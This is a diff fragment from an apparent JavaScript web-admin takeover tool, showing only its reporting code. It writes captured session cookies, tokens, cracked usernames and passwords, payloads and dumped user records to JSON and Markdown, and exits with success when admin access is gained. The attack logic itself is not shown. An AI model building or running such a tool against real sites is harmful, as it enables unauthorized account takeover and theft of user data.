+report.summary = { adminAccess: report.adminAccess, via: report.session?.via || null, findings: findings.map((f) => f.type), dumpEndpoints: (report.dump?.endpoints || []).length, users: (report.dump?.users || []).length };
+try { writeFileSync(OUT, JSON.stringify(report, null, 2), "utf8"); } catch (e) { report.errors.push({ writeOut: String(e.message || e) }); }
+try {
+  const md = [`# Web Admin Takeover Report`, ``, `- Target: ${TARGET}`, `- Time: ${report.startedAt} (${report.durationMs} ms)`, `- **adminAccess: ${report.adminAccess}**`, `- via: ${report.session?.via || "none"}`, `- session cookies: \`${(report.session?.cookies || "").slice(0, 160)}\``, `- token: \`${(report.session?.token || "").slice(0, 80)}\``, ``, `## Discovered`, ...report.discovered.paths.map((x) => `- ${x.path} → ${x.status}${x.adminLike ? " [admin-like]" : ""}${x.loginForm ? " [login-form]" : ""}`), ``, `## Login endpoints`, ...report.discovered.loginEndpoints.map((x) => `- ${x}`), ``, `## Findings`, ...findings.map((f) => `- **${f.type}** (${f.severity}) ${f.url || ""} ${f.username ? "user=" + f.username : ""} ${f.password ? "pass=" + f.password : ""} ${f.payload ? "payload=" + JSON.stringify(f.payload) : ""}`), ``, `## Admin dump`, ...(report.dump?.endpoints || []).map((x) => `- ${x.path} → ${x.status} (${x.length} bytes)`), ``, `## Users`, ...(report.dump?.users || []).map((u) => `- ${JSON.stringify(u)}`), ``, `## Steps`, "```json", JSON.stringify(report.steps, null, 2), "```"].join("\n");
+  writeFileSync(MD, md, "utf8");
+} catch (e) { report.errors.push({ writeMd: String(e.message || e) }); }
+if (JSON_MODE) console.log(JSON.stringify(report, null, 2));
+else console.log(JSON.stringify({ ok: report.adminAccess, target: TARGET, adminAccess: report.adminAccess, via: report.session?.via || null, findings: report.summary.findings, session: report.session ? { cookies: report.session.cookies?.slice(0, 160), token: report.session.token ? report.session.token.slice(0, 80) + "..." : "" } : null, users: (report.dump?.users || []).slice(0, 5), out: OUT, md: MD }, null, 2));
+process.exit(report.adminAccess ? 0 : 1);
